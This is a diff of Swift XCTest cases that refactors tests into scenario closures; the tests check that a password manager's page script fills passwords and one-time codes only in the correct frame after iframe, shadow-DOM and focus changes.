-    try await js("document.getElementById('cf').contentDocument.getElementById('cfp1').focus(); 0")
-    try await until { self.recorder.all("focus").contains { !$0.isMainFrame && $0.body["field"] as? String == "password" } }
-    let cfpFocus = try XCTUnwrap(recorder.all("focus").last { !$0.isMainFrame })
-    let cfpTok = try XCTUnwrap(cfpFocus.body["token"] as? String)
-    let cfpId = try XCTUnwrap(cfpFocus.body["fieldId"] as? Int)
-    try await js("document.getElementById('cf').contentDocument.getElementById('cfp2').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await PageScriptInjection.drainPage(webView, ms: 80)
-    try await dispatch(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                             token: cfpTok, username: "", password: "subframe-first-pw",
-                             expectedFieldId: cfpId, fromFocus: true))
-    let cfp1Val = try await js("document.getElementById('cf').contentDocument.getElementById('cfp1').value") as? String
-    let cfp2Val = try await js("document.getElementById('cf').contentDocument.getElementById('cfp2').value") as? String
-    XCTAssertEqual(cfp1Val, "subframe-first-pw", "unfocused pointerdown on second iframe field must not break first field's fill")
-    XCTAssertEqual(cfp2Val, "")
-    try await js("var tb0 = document.getElementById('topbtn'); tb0.focus(); tb0.blur(); 0")
-    let topActiveBefore65b = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(topActiveBefore65b, "BODY", "parent document must hold body focus before testing top-frame unfocused pointerdown")
+      try await p.js("document.getElementById('cf').contentDocument.getElementById('cfp1').focus(); 0")
+      try await p.until { p.recorder.all("focus").contains { !$0.isMainFrame && $0.body["field"] as? String == "password" } }
+      let cfpFocus = try XCTUnwrap(p.recorder.all("focus").last { !$0.isMainFrame })
+      let cfpTok = try XCTUnwrap(cfpFocus.body["token"] as? String)
+      let cfpId = try XCTUnwrap(cfpFocus.body["fieldId"] as? Int)
+      try await p.js("document.getElementById('cf').contentDocument.getElementById('cfp2').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 80)
+      try await p.dispatch(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                               token: cfpTok, username: "", password: "subframe-first-pw",
+                               expectedFieldId: cfpId, fromFocus: true))
+      let cfp1Val = try await p.js("document.getElementById('cf').contentDocument.getElementById('cfp1').value") as? String
+      let cfp2Val = try await p.js("document.getElementById('cf').contentDocument.getElementById('cfp2').value") as? String
+      XCTAssertEqual(cfp1Val, "subframe-first-pw", "unfocused pointerdown on second iframe field must not break first field's fill")
+      XCTAssertEqual(cfp2Val, "")
+      try await p.js("var tb0 = document.getElementById('topbtn'); tb0.focus(); tb0.blur(); 0")
+      let topActiveBefore65b = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(topActiveBefore65b, "BODY", "parent document must hold body focus before testing top-frame unfocused pointerdown")
 
-    // 65b. Focusing and blurring a button inside a child iframe invalidates a main-frame unfocused-pointer selection,
-    // while a window blur with body still active (native picker / Touch ID) keeps it alive.
-    try await js("document.getElementById('topc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await until { self.recorder.all("focus").contains { $0.isMainFrame && $0.body["field"] as? String == "code" } }
-    let topFocus = try XCTUnwrap(recorder.all("focus").last { $0.isMainFrame })
-    let topTok = try XCTUnwrap(topFocus.body["token"] as? String)
-    let topId = try XCTUnwrap(topFocus.body["fieldId"] as? Int)
-    let topBlursBefore65b = recorder.all("blur").count
-    try await js("window.dispatchEvent(new FocusEvent('blur')); 0")
-    try await PageScriptInjection.drainPage(webView, ms: 60)
-    let bodyBlurDetached = recorder.all("blur").dropFirst(topBlursBefore65b).contains {
-      $0.isMainFrame && $0.body["token"] as? String == topTok && $0.body["detached"] as? Bool == true
-    }
-    XCTAssertFalse(bodyBlurDetached, "window blur while body remains active must not retire top-frame unfocused-pointer selection")
-    try await js("""
-      window.__topWinBlurred = false;
-      window.addEventListener('blur', function () { window.__topWinBlurred = true; }, { once: true });
-      var cb = document.getElementById('cf').contentDocument.getElementById('cfbtn');
-      cb.focus();
-      cb.blur();
-      if (!window.__topWinBlurred) window.dispatchEvent(new FocusEvent('blur')); 0
-      """)
-    try await until {
-      self.recorder.all("blur").dropFirst(topBlursBefore65b).contains {
+      // 65b. Focusing and blurring a button inside a child iframe invalidates a main-frame unfocused-pointer selection,
+      // while a window blur with body still active (native picker / Touch ID) keeps it alive.
+      try await p.js("document.getElementById('topc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await p.until { p.recorder.all("focus").contains { $0.isMainFrame && $0.body["field"] as? String == "code" } }
+      let topFocus = try XCTUnwrap(p.recorder.all("focus").last { $0.isMainFrame })
+      let topTok = try XCTUnwrap(topFocus.body["token"] as? String)
+      let topId = try XCTUnwrap(topFocus.body["fieldId"] as? Int)
+      let topBlursBefore65b = p.recorder.all("blur").count
+      try await p.js("window.dispatchEvent(new FocusEvent('blur')); 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 60)
+      let bodyBlurDetached = p.recorder.all("blur").dropFirst(topBlursBefore65b).contains {
         $0.isMainFrame && $0.body["token"] as? String == topTok && $0.body["detached"] as? Bool == true
       }
-    }
-    // Remove #cf without focusing any parent element so neither focusin nor matchesLiveFocus can mask an unretired binding.
-    try await js("document.getElementById('cf').remove(); 0")
-    let topActiveAfter65b = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(topActiveAfter65b, "BODY")
-    let topReply = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                             token: topTok, code: "556677", expectedFieldId: topId, fromFocus: true))) as? [String: Any]
-    let topVal = try await js("document.getElementById('topc').value") as? String
-    XCTAssertEqual(topReply?["code"] as? Bool, false, "focusing inside a child iframe must invalidate a main-frame unfocused-pointer target")
-    XCTAssertEqual(topVal, "")
+      XCTAssertFalse(bodyBlurDetached, "window blur while body remains active must not retire top-frame unfocused-pointer selection")
+      try await p.js("""
+        window.__topWinBlurred = false;
+        window.addEventListener('blur', function () { window.__topWinBlurred = true; }, { once: true });
+        var cb = document.getElementById('cf').contentDocument.getElementById('cfbtn');
+        cb.focus();
+        cb.blur();
+        if (!window.__topWinBlurred) window.dispatchEvent(new FocusEvent('blur')); 0
+        """)
+      try await p.until {
+        p.recorder.all("blur").dropFirst(topBlursBefore65b).contains {
+          $0.isMainFrame && $0.body["token"] as? String == topTok && $0.body["detached"] as? Bool == true
+        }
+      }
+      // Remove #cf without focusing any parent element so neither focusin nor matchesLiveFocus can mask an unretired binding.
+      try await p.js("document.getElementById('cf').remove(); 0")
+      let topActiveAfter65b = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(topActiveAfter65b, "BODY")
+      let topReply = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                               token: topTok, code: "556677", expectedFieldId: topId, fromFocus: true))) as? [String: Any]
+      let topVal = try await p.js("document.getElementById('topc').value") as? String
+      XCTAssertEqual(topReply?["code"] as? Bool, false, "focusing inside a child iframe must invalidate a main-frame unfocused-pointer target")
+      XCTAssertEqual(topVal, "")
 
-    // 65c. When a button keeps focus during pointerdown (default click focus canceled), no picker opens;
-    // when that button blurs during pointerdown leaving body focus, top-frame unfocused-pointer fill succeeds.
-    let keptBtnFocusBefore = recorder.all("focus").count
-    try await js("document.getElementById('topbtn').focus(); document.getElementById('topc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await PageScriptInjection.drainPage(webView, ms: 120)
-    XCTAssertEqual(recorder.all("focus").count, keptBtnFocusBefore, "pointerdown while a button keeps focus must not open a picker")
+      // 65c. When a button keeps focus during pointerdown (default click focus canceled), no picker opens;
+      // when that button blurs during pointerdown leaving body focus, top-frame unfocused-pointer fill succeeds.
+      let keptBtnFocusBefore = p.recorder.all("focus").count
+      try await p.js("document.getElementById('topbtn').focus(); document.getElementById('topc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 120)
+      XCTAssertEqual(p.recorder.all("focus").count, keptBtnFocusBefore, "pointerdown while a button keeps focus must not open a picker")
 
-    let blurBtnFocusBefore = recorder.all("focus").count
-    try await js("""
-      var tb = document.getElementById('topbtn');
-      var tc = document.getElementById('topc');
-      tb.focus();
-      tc.addEventListener('pointerdown', function () { tb.blur(); }, { once: true });
-      tc.dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0
-      """)
-    try await until { self.recorder.all("focus").count > blurBtnFocusBefore }
-    let blurBtnId = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let blurBtnReply = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                                 token: topTok, code: "112233", expectedFieldId: blurBtnId, fromFocus: true))) as? [String: Any]
-    let blurBtnVal = try await js("document.getElementById('topc').value") as? String
-    XCTAssertEqual(blurBtnReply?["code"] as? Bool, true, "blurring a prior button during pointerdown must allow top-frame unfocused-pointer fill")
-    XCTAssertEqual(blurBtnVal, "112233")
+      let blurBtnFocusBefore = p.recorder.all("focus").count
+      try await p.js("""
+        var tb = document.getElementById('topbtn');
+        var tc = document.getElementById('topc');
+        tb.focus();
+        tc.addEventListener('pointerdown', function () { tb.blur(); }, { once: true });
+        tc.dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0
+        """)
+      try await p.until { p.recorder.all("focus").count > blurBtnFocusBefore }
+      let blurBtnId = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let blurBtnReply = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                                   token: topTok, code: "112233", expectedFieldId: blurBtnId, fromFocus: true))) as? [String: Any]
+      let blurBtnVal = try await p.js("document.getElementById('topc').value") as? String
+      XCTAssertEqual(blurBtnReply?["code"] as? Bool, true, "blurring a prior button during pointerdown must allow top-frame unfocused-pointer fill")
+      XCTAssertEqual(blurBtnVal, "112233")
+      },
 
-    // 66. A shadow host visited in the main frame and then adopted by a same-origin iframe must not publish fields under the main frame.
-    try await load("""
-      <div id="adhost"></div>
-      <iframe id="adfr" style="width:300px;height:120px;border:0" srcdoc="<body></body>"></iframe>
-      """)
-    for _ in 0..<100 {
-      if (try? await js("document.getElementById('adfr').contentDocument && document.getElementById('adfr').contentDocument.body ? 1 : 0") as? Int) == 1 { break }
-      try await Task.sleep(for: .milliseconds(20))
-    }
-    try await js("""
-      var host = document.getElementById('adhost');
-      var sr = host.attachShadow({ mode: 'open' });
-      sr.innerHTML = '<button id="adbtn" type="button" tabindex="0">Show</button>';
-      sr.getElementById('adbtn').focus();
-      var idoc = document.getElementById('adfr').contentDocument;
-      idoc.adoptNode(host);
-      idoc.body.appendChild(host);
-      var f = idoc.createElement('form');
-      f.action = 'javascript:void(0)';
-      var p = idoc.createElement('input');
-      p.id = 'adpw';
-      p.type = 'password';
-      p.style.cssText = 'width:150px;height:20px';
-      f.appendChild(p);
-      sr.appendChild(f);
-      var mut = document.createElement('div');
-      mut.id = 'admut';
-      document.body.appendChild(mut); 0
-      """)
-    try await PageScriptInjection.drainPage(webView, ms: 120)
-    let mainAdoptedFields = recorder.all("fields").filter { $0.isMainFrame }
-    XCTAssertTrue(mainAdoptedFields.isEmpty, "adopted shadow host moved into an iframe must not be reported by the main frame")
+      // 66. A shadow host visited in the main frame and then adopted by a same-origin iframe must not publish fields under the main frame.
+      Self.scenario("""
+        <div id="adhost"></div>
+        <iframe id="adfr" style="width:300px;height:120px;border:0" srcdoc="<body></body>"></iframe>
+        """) { p in
+      for _ in 0..<100 {
+        if (try? await p.js("document.getElementById('adfr').contentDocument && document.getElementById('adfr').contentDocument.body ? 1 : 0") as? Int) == 1 { break }
+        try await Task.sleep(for: .milliseconds(20))
+      }
+      try await p.js("""
+        var host = document.getElementById('adhost');
+        var sr = host.attachShadow({ mode: 'open' });
+        sr.innerHTML = '<button id="adbtn" type="button" tabindex="0">Show</button>';
+        sr.getElementById('adbtn').focus();
+        var idoc = document.getElementById('adfr').contentDocument;
+        idoc.adoptNode(host);
+        idoc.body.appendChild(host);
+        var f = idoc.createElement('form');
+        f.action = 'javascript:void(0)';
+        var p = idoc.createElement('input');
+        p.id = 'adpw';
+        p.type = 'password';
+        p.style.cssText = 'width:150px;height:20px';
+        f.appendChild(p);
+        sr.appendChild(f);
+        var mut = document.createElement('div');
+        mut.id = 'admut';
+        document.body.appendChild(mut); 0
+        """)
+      try await PageScriptInjection.drainPage(p.webView, ms: 120)
+      let mainAdoptedFields = p.recorder.all("fields").filter { $0.isMainFrame }
+      XCTAssertTrue(mainAdoptedFields.isEmpty, "adopted shadow host moved into an iframe must not be reported by the main frame")
+      },
 
-    // 67. Moving an unfocused input and its form into another document before the pointerdown timer fires must not publish focus under the old frame.
-    try await load("""
-      <form id="fmove" action="javascript:void(0)">
-        <input id="movec" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
-      </form>
-      <iframe id="movefr" style="width:300px;height:120px;border:0" srcdoc="<body></body>"></iframe>
-      """)
-    for _ in 0..<100 {
-      if (try? await js("document.getElementById('movefr').contentDocument && document.getElementById('movefr').contentDocument.body ? 1 : 0") as? Int) == 1 { break }
-      try await Task.sleep(for: .milliseconds(20))
-    }
-    let moveFocusBefore = recorder.all("focus").count
-    try await js("""
-      var c = document.getElementById('movec');
-      var f = document.getElementById('fmove');
-      c.dispatchEvent(new PointerEvent('pointerdown', { bubbles: true }));
-      var idoc = document.getElementById('movefr').contentDocument;
-      idoc.adoptNode(f);
-      idoc.body.appendChild(f); 0
-      """)
-    try await PageScriptInjection.drainPage(webView, ms: 120)
-    let mainMoveFocus = recorder.all("focus").dropFirst(moveFocusBefore).filter { $0.isMainFrame }
-    XCTAssertTrue(mainMoveFocus.isEmpty, "adopting a form into an iframe before pointerdown timer fires must not publish focus under the old frame")
+      // 67. Moving an unfocused input and its form into another document before the pointerdown timer fires must not publish focus under the old frame.
+      Self.scenario("""
+        <form id="fmove" action="javascript:void(0)">
+          <input id="movec" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
+        </form>
+        <iframe id="movefr" style="width:300px;height:120px;border:0" srcdoc="<body></body>"></iframe>
+        """) { p in
+      for _ in 0..<100 {
+        if (try? await p.js("document.getElementById('movefr').contentDocument && document.getElementById('movefr').contentDocument.body ? 1 : 0") as? Int) == 1 { break }
+        try await Task.sleep(for: .milliseconds(20))
+      }
+      let moveFocusBefore = p.recorder.all("focus").count
+      try await p.js("""
+        var c = document.getElementById('movec');
+        var f = document.getElementById('fmove');
+        c.dispatchEvent(new PointerEvent('pointerdown', { bubbles: true }));
+        var idoc = document.getElementById('movefr').contentDocument;
+        idoc.adoptNode(f);
+        idoc.body.appendChild(f); 0
+        """)
+      try await PageScriptInjection.drainPage(p.webView, ms: 120)
+      let mainMoveFocus = p.recorder.all("focus").dropFirst(moveFocusBefore).filter { $0.isMainFrame }
+      XCTAssertTrue(mainMoveFocus.isEmpty, "adopting a form into an iframe before pointerdown timer fires must not publish focus under the old frame")
+      },
 
-    // 68. Adopting a watched password input into an iframe detaches its old document listeners so focusout in the
-    // iframe does not emit a main-frame blur.
-    try await load("""
-      <form id="fadp" action="javascript:void(0)">
-        <input id="adpu" name="username" autocomplete="username" style="width:150px;height:20px">
-        <input id="adpp" type="password" autocomplete="current-password" style="width:150px;height:20px">
-      </form>
-      <iframe id="adpfr" style="width:300px;height:120px;border:0" srcdoc="<body></body>"></iframe>
-      """)
-    for _ in 0..<100 {
-      if (try? await js("document.getElementById('adpfr').contentDocument && document.getElementById('adpfr').contentDocument.body ? 1 : 0") as? Int) == 1 { break }
-      try await Task.sleep(for: .milliseconds(20))
-    }
-    try await js("document.getElementById('adpp').focus(); 0")
-    try await until { self.recorder.all("focus").contains { $0.isMainFrame && $0.body["field"] as? String == "password" } }
-    try await js("""
-      var f = document.getElementById('fadp');
-      var idoc = document.getElementById('adpfr').contentDocument;
-      idoc.adoptNode(f);
-      idoc.body.appendChild(f); 0
-      """)
-    try await PageScriptInjection.drainPage(webView, ms: 80)
-    let adpMainBlurBefore = recorder.all("blur").filter { $0.isMainFrame }.count
-    try await js("var p = document.getElementById('adpfr').contentDocument.getElementById('adpp'); p.dispatchEvent(new FocusEvent('focusout', { bubbles: true })); 0")
-    try await PageScriptInjection.drainPage(webView, ms: 80)
-    let adpMainBlurAfter = recorder.all("blur").filter { $0.isMainFrame }.count
-    XCTAssertEqual(adpMainBlurAfter, adpMainBlurBefore, "focusout on an adopted password input inside an iframe must not emit a main-frame blur")
+      // 68. Adopting a watched password input into an iframe detaches its old document listeners so focusout in the
+      // iframe does not emit a main-frame blur.
+      Self.scenario("""
+        <form id="fadp" action="javascript:void(0)">
+          <input id="adpu" name="username" autocomplete="username" style="width:150px;height:20px">
+          <input id="adpp" type="password" autocomplete="current-password" style="width:150px;height:20px">
+        </form>
+        <iframe id="adpfr" style="width:300px;height:120px;border:0" srcdoc="<body></body>"></iframe>
+        """) { p in
+      for _ in 0..<100 {
+        if (try? await p.js("document.getElementById('adpfr').contentDocument && document.getElementById('adpfr').contentDocument.body ? 1 : 0") as? Int) == 1 { break }
+        try await Task.sleep(for: .milliseconds(20))
+      }
+      try await p.js("document.getElementById('adpp').focus(); 0")
+      try await p.until { p.recorder.all("focus").contains { $0.isMainFrame && $0.body["field"] as? String == "password" } }
+      try await p.js("""
+        var f = document.getElementById('fadp');
+        var idoc = document.getElementById('adpfr').contentDocument;
+        idoc.adoptNode(f);
+        idoc.body.appendChild(f); 0
+        """)
+      try await PageScriptInjection.drainPage(p.webView, ms: 80)
+      let adpMainBlurBefore = p.recorder.all("blur").filter { $0.isMainFrame }.count
+      try await p.js("var p = document.getElementById('adpfr').contentDocument.getElementById('adpp'); p.dispatchEvent(new FocusEvent('focusout', { bubbles: true })); 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 80)
+      let adpMainBlurAfter = p.recorder.all("blur").filter { $0.isMainFrame }.count
+      XCTAssertEqual(adpMainBlurAfter, adpMainBlurBefore, "focusout on an adopted password input inside an iframe must not emit a main-frame blur")
+      },
+    ])
   }
 }
